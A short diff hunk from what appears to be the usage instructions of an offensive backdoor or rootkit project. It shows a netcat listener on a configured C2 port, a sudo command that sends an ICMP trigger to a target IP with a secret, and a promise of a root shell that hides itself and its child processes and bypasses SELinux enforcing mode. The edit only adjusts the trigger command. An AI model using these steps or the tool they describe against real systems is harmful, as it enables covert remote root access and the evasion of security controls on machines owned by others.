@@ -219,7 +219,7 @@ nc -lvnp 8443  # Use your configured C2_PORT
 
 **2. Send ICMP trigger:**
 ```bash
-sudo python3 scripts/trigger.py <target_ip>
+sudo -E python3 scripts/trigger.py <target_ip>   # TRIGGER_SECRET must be exported
 ```
 
 **3. Receive root shell** (automatically hidden with all child processes, SELinux enforcing mode bypassed if active)
